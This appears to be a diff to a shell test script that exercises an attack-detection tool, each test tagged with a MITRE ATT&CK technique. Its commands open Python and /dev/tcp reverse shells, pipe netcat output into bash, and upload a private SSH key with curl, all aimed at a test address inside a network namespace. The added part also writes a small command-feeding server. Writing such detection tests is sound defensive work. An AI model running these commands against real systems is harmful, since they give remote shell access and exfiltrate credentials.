@@ -220,6 +220,27 @@ try "shell that talks to the internet itself [T1059]" 'bash, which has no busine
 try "shell run from another computer [T1059]" 'takes its commands from' "printf 'import socket, subprocess\\ns = socket.create_connection((\"$far\", 4444))\\nsubprocess.run([\"sh\"], stdin=s, stdout=s, timeout=10)\\n' >~/work/wire.py && python3 ~/work/wire.py; true"
 try "script that calls an address without a name [T1571]" 'reach[.]py|203[.]0[.]113[.]1:4444.*python' "printf 'import socket, time\ns = socket.create_connection((\"$far\", 4444))\ns.send(b\"GET / HTTP/1.0\\\\r\\\\n\\\\r\\\\n\")\ntime.sleep(12)\n' >~/work/reach.py && python3 ~/work/reach.py"
 try "shell that sends and is gone at once [T1059]" 'sh.*4444|4444' "bash -c '(exec 3<>/dev/tcp/$far/4444; echo x >&3) 2>/dev/null; true'"
+cat >~/work/feed.py <<'X'
+import socket, threading, time
+def serve(port, stay):
+    s = socket.create_server(("0.0.0.0", port))
+    while True:
+        c, _ = s.accept()
+        def feed(c=c):
+            c.sendall(b"echo fed >>/tmp/fed\n")
+            time.sleep(stay)
+            c.shutdown(socket.SHUT_RDWR)
+        threading.Thread(target=feed).start()
+threading.Thread(target=serve, args=(4445, 20)).start()
+serve(4446, 0)
+X
+sudo setsid ip netns exec far python3 ~/work/feed.py >/dev/null 2>&1 </dev/null &
+sleep 2
+raw=nc
+command -v nc >/dev/null || raw=raw_curl
+raw_curl() { curl -sN "telnet://$1:$2"; }
+try "nc | bash, kept open [T1059.004]" 'takes its commands from .*:4445' "sleep 15 | $raw $far 4445 | bash; true"
+try "nc | bash, gone at once [T1059.004]" 'takes its commands from .*:4446' "$raw $far 4446 </dev/null | bash; true"
 try "script that sends and is gone at once [T1059]" 'quick[.]py' "printf 'import socket\\nsocket.create_connection((\"$far\", 4444)).send(b\"x\")\\n' >~/work/quick.py && python3 ~/work/quick.py"
 try "keys sent with the system's curl [T1048.003]" 'curl' "systemd-run --user --wait -q curl -s -F k=@\$HOME/.ssh/id_ed25519 http://$far:8000/ -o /dev/null; sleep 3; true"
 try "port open to the network [T1205]" 'opened TCP port 4455' "timeout 20 python3 -m http.server 4455; true"
